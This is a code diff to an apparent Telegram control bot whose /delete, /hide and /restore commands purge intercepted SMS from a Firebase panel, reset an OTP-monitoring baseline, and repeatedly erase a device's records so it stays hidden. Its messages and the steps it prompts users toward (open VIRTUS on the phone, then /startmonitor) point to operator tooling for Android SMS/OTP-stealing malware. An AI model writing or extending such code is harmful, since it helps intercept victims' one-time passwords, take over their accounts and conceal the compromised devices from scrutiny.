@@ -1495,13 +1495,14 @@ async def delete_command(update: Update, context: ContextTypes.DEFAULT_TYPE) -> 
         )
         host = panel.replace("https://", "").split("/")[0]
         await update.message.reply_text(
-            "✅ <b>DELETE</b>\n"
+            "✅ <b>SMS delete ho gaye</b>\n"
             "<pre>"
             f"📱 Device: {device.name}\n"
-            f"🗄️ Panel: {host}\n"
-            f"🗑️ messages/{device.name} cleared\n"
-            "Bot baseline bhi reset (agar device DB me hai)."
-            "</pre>",
+            f"🗄️ Firebase: {host}\n"
+            f"🗑️ messages/{device.name} — purane + naye SMS hata diye\n"
+            "📊 Bot OTP baseline reset (device DB me ho to)."
+            "</pre>\n"
+            "Ab <code>/hide</code> ya seedha <code>/restore</code> → phir <code>/startmonitor</code>",
             parse_mode="HTML",
         )
         if not n:
@@ -1517,7 +1518,7 @@ async def delete_command(update: Update, context: ContextTypes.DEFAULT_TYPE) -> 
 
 async def hide_command(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     """Every ~1s remove device nodes from Firebase (APK re-add = flash hide)."""
-    from app.firebase_device_admin import hide_active, start_hide_device, stop_hide_device
+    from app.firebase_device_admin import start_hide_device, stop_hide_device
 
     if not await reply_if_unauthorized(update):
         return
@@ -1536,7 +1537,9 @@ async def hide_command(update: Update, context: ContextTypes.DEFAULT_TYPE) -> No
         device_id = _normalize_device_id_args(args[:-1])
         stopped = await stop_hide_device(device_id)
         await update.message.reply_text(
-            "✅ Hide loop band." if stopped else "ℹ️ Hide pehle se band tha.",
+            "✅ <b>Hide band.</b> Device Firebase par dubara dikhega (APK / restore se)."
+            if stopped
+            else "ℹ️ Hide pehle se band tha.",
             parse_mode="HTML",
         )
         return
@@ -1549,18 +1552,19 @@ async def hide_command(update: Update, context: ContextTypes.DEFAULT_TYPE) -> No
         if state == "already":
             await update.message.reply_text(
                 f"ℹ️ <code>{device.name}</code> pehle se hide chal raha hai.\n"
-                f"Band: <code>/restore {device.name}</code>",
+                f"Wapas lao: <code>/restore {device.name}</code>",
                 parse_mode="HTML",
             )
             return
         await update.message.reply_text(
-            "✅ <b>HIDE ON</b>\n"
+            "✅ <b>Device hide — Firebase done</b>\n"
             "<pre>"
             f"📱 {device.name}\n"
             f"🗄️ {host}\n"
-            "⏱️ Har 1s devices/clients node delete\n"
-            "↩️ Wapas: /restore <device_id>"
-            "</pre>",
+            "👻 Device Firebase se bar-bar hata diya jayega (~1 sec)\n"
+            "📩 SMS delete alag tha (/delete) — woh wapas nahi aate"
+            "</pre>\n"
+            f"Wapas lane ke liye: <code>/restore {device.name}</code>",
             parse_mode="HTML",
         )
     except ValueError as exc:
@@ -1586,18 +1590,30 @@ async def restore_command(update: Update, context: ContextTypes.DEFAULT_TYPE) ->
         device, profile, panel = await resolve_admin_device(db, user.id, device_id)
         count = await restore_device_on_panel(panel, device.name, profile, device)
         host = panel.replace("https://", "").split("/")[0]
+        if getattr(device, "id", None):
+            from app.firebase_sms_sync import clear_profile_inbox_freeze, clear_sms_baseline
+
+            clear_profile_inbox_freeze(profile)
+            clear_sms_baseline(device)
+            db.commit()
+            asyncio.create_task(_background_sync_device(device.id, user.id))
+            asyncio.create_task(sync_profile_for_user(user.id))
+        ok_line = (
+            "✅ Restore successfully — device Firebase par wapas aa gaya."
+            if count > 0
+            else "⚠️ Restore chala, lekin kuch nodes khali the — phone par VIRTUS kholo, 1 min wait."
+        )
         await update.message.reply_text(
-            "✅ <b>RESTORE</b>\n"
+            f"{ok_line}\n"
             "<pre>"
             f"📱 {device.name}\n"
             f"🗄️ {host}\n"
-            f"🔁 Nodes restored: {count}\n"
-            "Hide loop band ho gaya."
-            "</pre>",
+            f"🔁 Firebase nodes: {count}\n"
+            "🔓 Hide loop band"
+            "</pre>\n"
+            "Ab: <code>/stop</code> → <code>/startmonitor</code> (ya SIM card se START)",
             parse_mode="HTML",
         )
-        if getattr(device, "id", None):
-            asyncio.create_task(_background_sync_device(device.id, user.id))
     except ValueError as exc:
         await update.message.reply_text(f"❌ {exc}", parse_mode="HTML")
     except Exception as exc:
